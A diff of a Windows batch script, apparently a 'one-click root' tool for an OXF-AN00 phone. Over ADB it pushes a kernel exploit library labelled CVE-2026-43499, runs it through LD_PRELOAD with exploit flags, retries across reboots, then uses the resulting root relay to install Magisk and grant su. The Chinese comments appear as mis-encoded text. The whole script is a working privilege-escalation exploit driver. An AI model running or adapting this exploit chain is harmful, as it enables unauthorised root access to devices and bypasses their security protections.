@@ -1,9 +1,10 @@
 @echo off
+chcp 65001 >/dev/null 2>&1
 setlocal enabledelayedexpansion
-title Ò»¼ü root + Magisk - OXF-AN00
+title ä¸€é”® root + Magisk - OXF-AN00
 cd /d "%~dp0"
 
-rem ---- ADB ½âÎö£ºÓÅÏÈÓÃ REPRO_ADB Ö¸¶¨µÄÒÑ´æÔÚÎÄ¼ş£¬·ñÔòÓÃ PATH ÀïµÄ adb ----
+rem ---- ADB è§£æï¼šä¼˜å…ˆç”¨ REPRO_ADB æŒ‡å®šçš„å·²å­˜åœ¨æ–‡ä»¶ï¼Œå¦åˆ™ç”¨ PATH é‡Œçš„ adb ----
 if not defined REPRO_ADB set "REPRO_ADB=adb"
 set "ADB=%REPRO_ADB%"
 if exist "%REPRO_ADB%" (
@@ -12,13 +13,13 @@ if exist "%REPRO_ADB%" (
   set "ADB=adb"
 )
 
-rem ---- ²ÎÊı ----
+rem ---- å‚æ•° ----
 set "ROUNDS=3"
 if not "%~1"=="" (
   set "ROUNDS=%~1"
   echo %ROUNDS%| findstr /r "^[0-9][0-9]*$" >nul 2>&1
   if errorlevel 1 (
-    echo [x] ÂÖÊı²ÎÊıÎŞĞ§: %~1£¬Ê¹ÓÃÄ¬ÈÏ 3
+    echo [x] è½®æ•°å‚æ•°æ— æ•ˆ: %~1ï¼Œä½¿ç”¨é»˜è®¤ 3
     set "ROUNDS=3"
   )
 )
@@ -29,33 +30,33 @@ set "RDIR=/data/local/tmp/magisk-adb"
 set "OUTF=%TEMP%\repro_exp.txt"
 set "ENVSTR=LD_PRELOAD=/data/local/tmp/cve.so EXP_LOG=1 ROOTSVC=1 SVC_SID=73 SVC_FINAL_INIT=1 SVC_CTX_NAME=off EXPLOIT_ATTEMPTS=8 SVC_PERM=1 SKIP_CGROUP=1 SKIP_HU=1 NO_KEEPER=1 /system/bin/true"
 
-rem ================= ÈÕÖ¾ =================
+rem ================= æ—¥å¿— =================
 set "LOGDIR=%~dp0logs"
 if not exist "%LOGDIR%" mkdir "%LOGDIR%"
 set "LOG=%LOGDIR%\oneclick_%RANDOM%%RANDOM%.log"
 > "%LOG%" echo [oneclick] %DATE% %TIME%  ROUNDS=%ROUNDS% MOD=%MODZIP%
 
 call :say "============================================================"
-call :say "        Ò»¼ü root + Magisk   OXF-AN00 / CVE-2026-43499 (5.10.43 / HarmonyOS 4.2.x)"
+call :say "        ä¸€é”® root + Magisk   OXF-AN00 / CVE-2026-43499 (5.10.43 / HarmonyOS 4.2.x)"
 call :say "============================================================"
-call :say "  ÌáÈ¨ÖØÊÔÂÖÊı: %ROUNDS%"
-call :say "  ÈÕÖ¾ÎÄ¼ş: %LOG%"
-if not "%MODZIP%"=="" call :say "  ¸½´øÄ£¿é: %MODZIP%"
+call :say "  ææƒé‡è¯•è½®æ•°: %ROUNDS%"
+call :say "  æ—¥å¿—æ–‡ä»¶: %LOG%"
+if not "%MODZIP%"=="" call :say "  é™„å¸¦æ¨¡å—: %MODZIP%"
 call :say ""
 
 rem ============================================================
-rem  ½×¶Î 0: ÒÑÓĞ root ¾ÍÌø¹ıÌáÈ¨
+rem  é˜¶æ®µ 0: å·²æœ‰ root å°±è·³è¿‡ææƒ
 rem ============================================================
 %ADB% push "%~dp0bin\hu" /data/local/tmp/hu <nul >> "%LOG%" 2>&1
 %ADB% shell chmod 755 /data/local/tmp/hu <nul >> "%LOG%" 2>&1
 %ADB% shell /data/local/tmp/hu -c id <nul > "%TEMP%\r_pre.txt" 2>nul
 findstr /c:"uid=0" "%TEMP%\r_pre.txt" >nul 2>&1
 if errorlevel 1 goto PHASE1
-call :say "  [i] ¼ì²âµ½ÒÑÓĞ root Í¨µÀ£¨relay »¹»î×Å£©£¬Ìø¹ıÌáÈ¨"
+call :say "  [i] æ£€æµ‹åˆ°å·²æœ‰ root é€šé“ï¼ˆrelay è¿˜æ´»ç€ï¼‰ï¼Œè·³è¿‡ææƒ"
 goto PHASE2
 
 rem ============================================================
-rem  ½×¶Î 1: ÌáÈ¨
+rem  é˜¶æ®µ 1: ææƒ
 rem ============================================================
 :PHASE1
 set /a ROUND=0
@@ -64,19 +65,19 @@ set /a ROUND=0
 set /a ROUND+=1
 if %ROUND% GTR %ROUNDS% goto FAIL
 call :say ""
-call :say "---------- [½×¶Î1] ÌáÈ¨  µÚ %ROUND%/%ROUNDS% ÂÖ ----------"
+call :say "---------- [é˜¶æ®µ1] ææƒ  ç¬¬ %ROUND%/%ROUNDS% è½® ----------"
 
 call :WAIT_BOOT
 if not "%BC%"=="1" goto TRY
 
-%ADB% shell rm -f /data/local/tmp/.cve_miscfops_poison /data/local/tmp/exp.log <nul >> "%LOG%" 2>&1
+%ADB% shell rm -f /data/local/tmp/exp.log <nul >> "%LOG%" 2>&1
 %ADB% push "%~dp0bin\cve-2026-43499" /data/local/tmp/cve.so <nul >> "%LOG%" 2>&1
 
-call :say "  Ö´ĞĞ exploit..."
+call :say "  æ‰§è¡Œ exploit..."
 %ADB% shell "%ENVSTR%" <nul > "%OUTF%" 2>&1
 type "%OUTF%" >> "%LOG%" 2>nul
 
-rem ³É¹¦ÅĞ¾İ£º±ØĞëÍ¬Ê±ÓĞ redirect live ºÍ root=1
+rem æˆåŠŸåˆ¤æ®ï¼šå¿…é¡»åŒæ—¶æœ‰ redirect live å’Œ root=1
 findstr /c:"redirect live" "%OUTF%" >nul 2>&1
 if errorlevel 1 goto NO_PERMISSIVE
 findstr /c:"root=1" "%OUTF%" >nul 2>&1
@@ -84,7 +85,7 @@ if errorlevel 1 goto NO_PERMISSIVE
 findstr /c:"exploit completed" "%OUTF%" >nul 2>&1
 if errorlevel 1 goto NO_PERMISSIVE
 
-call :say "  [OK] ÌáÈ¨³É¹¦"
+call :say "  [OK] ææƒæˆåŠŸ"
 findstr /c:"redirect live" /c:"exploit completed" "%OUTF%"
 findstr /c:"redirect live" /c:"exploit completed" "%OUTF%" >> "%LOG%"
 findstr /c:"slide=" "%OUTF%" > "%~dp0logs\last_slide_line.txt" 2>nul
@@ -94,14 +95,14 @@ findstr /c:"slide=" "%OUTF%" > "%~dp0logs\last_slide_line.txt" 2>nul
 %ADB% shell /data/local/tmp/hu -c id <nul > "%TEMP%\r_id.txt" 2>nul
 findstr /c:"uid=0" "%TEMP%\r_id.txt" >nul 2>&1
 if not errorlevel 1 (
-  call :say "  [OK] root Í¨µÀ: hu (relay)"
+  call :say "  [OK] root é€šé“: hu (relay)"
   goto PHASE2
 )
-call :say "  [!] relay(hu) ²»¿ÉÓÃ£¬µ« exploit ÒÑ±¨³É¹¦ -- ¼ÌĞø³¢ÊÔ"
+call :say "  ã€æç¤ºã€‘ relay(hu) ä¸å¯ç”¨ï¼Œä½† exploit å·²æŠ¥æˆåŠŸ -- ç»§ç»­å°è¯•"
 goto PHASE2
 
 :NO_PERMISSIVE
-call :say "  [x] ±¾ÂÖÊ§°Ü£¨no redirect live / no root=1£©"
+call :say "  [x] æœ¬è½®å¤±è´¥ï¼ˆno redirect live / no root=1ï¼‰"
 findstr /c:"leak failed" /c:"cfi stage failed" "%OUTF%" 2>nul | findstr /v /c:"exploit completed" > "%TEMP%\r_fail.txt" 2>nul
 type "%TEMP%\r_fail.txt" 2>nul
 type "%TEMP%\r_fail.txt" >> "%LOG%" 2>nul
@@ -109,7 +110,7 @@ goto :RETRY
 
 :RETRY
 if %ROUND% GEQ %ROUNDS% goto FAIL
-call :say "  ÖØÆôÉè±¸ÖØÊÔ..."
+call :say "  é‡å¯è®¾å¤‡é‡è¯•..."
 %ADB% kill-server >nul 2>&1
 ping -n 3 127.0.0.1 >nul
 %ADB% start-server >nul 2>&1
@@ -122,16 +123,16 @@ if not "%BC%"=="1" (
   ping -n 6 127.0.0.1 >nul
   goto WAITBOOT2
 )
-call :say "  ÒÑ¿ª»ú"
+call :say "  å·²å¼€æœº"
 goto TRY
 
-rem ---- µÈ´ı boot_completed=1 ----
+rem ---- ç­‰å¾… boot_completed=1 ----
 :WAIT_BOOT
 set "BC="
 %ADB% shell getprop sys.boot_completed <nul > "%TEMP%\r_bc.txt" 2>nul
 set /p BC=<"%TEMP%\r_bc.txt"
 if not "%BC%"=="1" (
-  call :say "  µÈ´ıÉè±¸Æô¶¯..."
+  call :say "  ç­‰å¾…è®¾å¤‡å¯åŠ¨..."
   ping -n 6 127.0.0.1 >nul
 )
 goto :eof
@@ -139,51 +140,51 @@ goto :eof
 :FAIL
 call :say ""
 call :say "============================================================"
-call :say "  [FAIL] %ROUNDS% ÂÖÌáÈ¨¶¼Ê§°Ü"
-call :say "  ½¨Òé: Éè±¸ÀäÈ´ 10-15 ·ÖÖÓºóÔÙÊÔ"
-call :say "  ÈÕÖ¾: %LOG%"
+call :say "  [FAIL] %ROUNDS% è½®ææƒéƒ½å¤±è´¥"
+call :say "  å»ºè®®: è®¾å¤‡å†·å´ 10-15 åˆ†é’Ÿåå†è¯•"
+call :say "  æ—¥å¿—: %LOG%"
 call :say "============================================================"
 echo.
 pause
 exit /b 1
 
 rem ============================================================
-rem  ½×¶Î 2: ×° Magisk
+rem  é˜¶æ®µ 2: è£… Magisk
 rem ============================================================
 :PHASE2
 call :say ""
-call :say "---------- [½×¶Î2] °²×° Magisk ----------"
+call :say "---------- [é˜¶æ®µ2] å®‰è£… Magisk ----------"
 
-if not exist "%~dp0bin\magisk-payload\arm64-v8a\magisk" goto NOPAYLOAD
-if not exist "%~dp0bin\magisk-43499-device.sh" goto NOPAYLOAD
+if not exist "%~dp0magisk-payload\arm64-v8a\magisk" goto NOPAYLOAD
+if not exist "%~dp0payload\magisk-43499-device.sh" goto NOPAYLOAD
 
-call :say "  È·±£ relay ¿Í»§¶Ë hu ¾ÍÎ»..."
+call :say "  ç¡®ä¿ relay å®¢æˆ·ç«¯ hu å°±ä½..."
 %ADB% push "%~dp0bin\hu" /data/local/tmp/hu <nul >> "%LOG%" 2>&1
 %ADB% shell chmod 755 /data/local/tmp/hu <nul >> "%LOG%" 2>&1
 
-call :say "  ²¿Êğ Magisk ÎÄ¼ş..."
+call :say "  éƒ¨ç½² Magisk æ–‡ä»¶..."
 %ADB% shell mkdir -p %RDIR%/assets <nul >> "%LOG%" 2>&1
 for %%f in (magisk magisk32 magiskboot magiskinit magiskpolicy busybox) do (
-  %ADB% push "%~dp0bin\magisk-payload\arm64-v8a\%%f" "%RDIR%/%%f" <nul >> "%LOG%" 2>&1
+  %ADB% push "%~dp0magisk-payload\arm64-v8a\%%f" "%RDIR%/%%f" <nul >> "%LOG%" 2>&1
 )
 for %%f in (addon.d.sh app_functions.sh boot_patch.sh module_installer.sh uninstaller.sh util_functions.sh) do (
-  %ADB% push "%~dp0bin\magisk-payload\assets\%%f" "%RDIR%/assets/%%f" <nul >> "%LOG%" 2>&1
+  %ADB% push "%~dp0magisk-payload\assets\%%f" "%RDIR%/assets/%%f" <nul >> "%LOG%" 2>&1
 )
-%ADB% push "%~dp0bin\magisk-43499-device.sh" "%RDIR%/setup.sh" <nul >> "%LOG%" 2>&1
+%ADB% push "%~dp0payload\magisk-43499-device.sh" "%RDIR%/setup.sh" <nul >> "%LOG%" 2>&1
 %ADB% shell chmod -R 755 %RDIR% <nul >> "%LOG%" 2>&1
 
 set "MODARG="
 if "%MODZIP%"=="" goto DO_UP
-call :say "  ÍÆËÍÄ£¿é: %MODZIP%"
+call :say "  æ¨é€æ¨¡å—: %MODZIP%"
 %ADB% push "%MODZIP%" /data/local/tmp/repro_module.zip <nul >> "%LOG%" 2>&1
 if errorlevel 1 (
-  call :say "  [!] Ä£¿éÍÆËÍÊ§°Ü£¬Ö»×° Magisk"
+  call :say "  ã€æç¤ºã€‘ æ¨¡å—æ¨é€å¤±è´¥ï¼Œåªè£… Magisk"
   goto DO_UP
 )
 set "MODARG= /data/local/tmp/repro_module.zip"
 
 :DO_UP
-call :say "  Ö´ĞĞ Magisk live °²×°£¨Í£/Æğ zygote£¬ÆÁÄ»»áÉÁ£©..."
+call :say "  æ‰§è¡Œ Magisk live å®‰è£…ï¼ˆåœ/èµ· zygoteï¼Œå±å¹•ä¼šé—ªï¼‰..."
 %ADB% shell /data/local/tmp/hu sh %RDIR%/setup.sh up%MODARG% <nul > "%TEMP%\r_up.txt" 2>&1
 >> "%LOG%" type "%TEMP%\r_up.txt"
 findstr /c:"magiskd" "%TEMP%\r_up.txt" >nul 2>&1
@@ -195,55 +196,68 @@ for /f "usebackq delims=" %%l in ("%TEMP%\r_up.txt") do (
 %ADB% shell pm list packages <nul > "%TEMP%\r_pkg.txt" 2>nul
 findstr /c:"com.topjohnwu.magisk" "%TEMP%\r_pkg.txt" >nul 2>&1
 if not errorlevel 1 goto GETUID
-call :say "  °²×° Magisk ¹ÜÀíÆ÷..."
-%ADB% install -r -g "%~dp0bin\Magisk-31.1.apk" <nul >> "%LOG%" 2>&1
+set "APK=%~dp0Magisk-31.1.apk"
+if not exist "%APK%" set "APK=%~dp0bin\Magisk-31.1.apk"
+if not exist "%APK%" goto NOAPK
+call :say "  å®‰è£… Magisk ç®¡ç†å™¨ï¼ˆpm install-create ä¸‰æ®µå¼ï¼‰..."
+%ADB% push "%APK%" /data/local/tmp/m.apk <nul >> "%LOG%" 2>&1
+%ADB% shell pm install-create -r -g <nul > "%TEMP%\r_sess.txt" 2>&1
+set "SESS="
+for /f "tokens=2 delims=[]" %%a in ('findstr /r /c:"\[[0-9][0-9]*\]" "%TEMP%\r_sess.txt"') do set "SESS=%%a"
+if defined SESS (
+  %ADB% shell pm install-write %SESS% base /data/local/tmp/m.apk <nul >> "%LOG%" 2>&1
+  %ADB% shell pm install-commit %SESS% <nul >> "%LOG%" 2>&1
+)
+goto GETUID
+:NOAPK
+call :say "  ã€æç¤ºã€‘ æœªæ‰¾åˆ° Magisk-31.1.apkï¼Œè·³è¿‡ç®¡ç†å™¨å®‰è£…ï¼ˆä¸å½±å“ suï¼‰"
 :GETUID
 
 %ADB% shell cmd package list packages -U com.topjohnwu.magisk <nul > "%TEMP%\r_uid.txt" 2>nul
 set "MGRUID="
 for /f "tokens=2 delims=: " %%a in ('findstr /c:"uid:" "%TEMP%\r_uid.txt"') do set "MGRUID=%%a"
 if "%MGRUID%"=="" set "MGRUID=10120"
-call :say "  ÊÚÈ¨ su£¨shell + ¹ÜÀíÆ÷ uid=%MGRUID%£©..."
-%ADB% push "%~dp0bin\grant.sh" /data/local/tmp/grant.sh <nul >> "%LOG%" 2>&1
+call :say "  æˆæƒ suï¼ˆshell + ç®¡ç†å™¨ uid=%MGRUID%ï¼‰..."
+%ADB% push "%~dp0payload\grant.sh" /data/local/tmp/grant.sh <nul >> "%LOG%" 2>&1
 %ADB% shell /data/local/tmp/hu sh /data/local/tmp/grant.sh 2000 %MGRUID% <nul >> "%LOG%" 2>&1
 
 rem ============================================================
-rem  ½×¶Î 3: ½á¹û
+rem  é˜¶æ®µ 3: ç»“æœ
 rem ============================================================
 call :say ""
 call :say "============================================================"
-call :say "  ½á¹û"
+call :say "  ç»“æœ"
 call :say "============================================================"
 %ADB% shell /data/local/tmp/hu -c id <nul 2>&1 | findstr /c:"uid=0"
 %ADB% shell /data/local/tmp/hu magisk -v <nul 2>&1
 %ADB% shell /data/local/tmp/hu ls /debug_ramdisk/.magisk/zygisk <nul > "%TEMP%\r_z.txt" 2>nul
 findstr /c:"No such" "%TEMP%\r_z.txt" >nul 2>&1
-if errorlevel 1 (echo   Zygisk: ÒÑÆôÓÃ) else (echo   Zygisk: Î´ÆôÓÃ)
+if errorlevel 1 (echo   Zygisk: å·²å¯ç”¨) else (echo   Zygisk: æœªå¯ç”¨)
 %ADB% shell /data/local/tmp/hu ls /data/adb/modules <nul > "%TEMP%\r_m.txt" 2>nul
 set "MODS="
 set /p MODS=<"%TEMP%\r_m.txt"
-if "%MODS%"=="" (echo   Ä£¿é  : ÎŞ) else (echo   Ä£¿é  : %MODS%)
+if "%MODS%"=="" (echo   æ¨¡å—  : æ— ) else (echo   æ¨¡å—  : %MODS%)
 echo.
 if "%MODZIP%"=="" goto NEXT_HINT
-echo   Ä£¿éÒÑ×°Èë£¬ĞèÒªÈíÖØÆôÉúĞ§:  soft_reboot.bat
+echo   æ¨¡å—å·²è£…å…¥ï¼Œéœ€è¦è½¯é‡å¯ç”Ÿæ•ˆ:  soft_reboot.bat
 goto END
 :NEXT_HINT
-echo   ÏÂÒ»²½:
-echo     Ä£¿é¼ÓÔØÆ÷.bat     ×°Ä£¿é£¨ÍÏÈë zip£©
-echo     soft_reboot.bat    ÈíÖØÆô
+echo   ä¸‹ä¸€æ­¥:
+echo     ghostlock.bat     è£…æ¨¡å—ï¼ˆæ‹–å…¥ zipï¼‰
+echo     soft_reboot.bat    è½¯é‡å¯
 :END
 call :say "============================================================"
-call :say "  ÈÕÖ¾ÒÑ±£´æ: %LOG%"
+call :say "  æ—¥å¿—å·²ä¿å­˜: %LOG%"
 echo.
 pause
 exit /b 0
 
 :NOPAYLOAD
-call :say "  [X] È±ÉÙ payload"
+call :say "  [X] ç¼ºå°‘ payload"
 pause
 exit /b 1
 
-rem ================= Ë«Ğ´Êä³ö =================
+rem ================= åŒå†™è¾“å‡º =================
 :say
 echo(%~1
 if not "%~1"=="" echo(%~1>> "%LOG%"
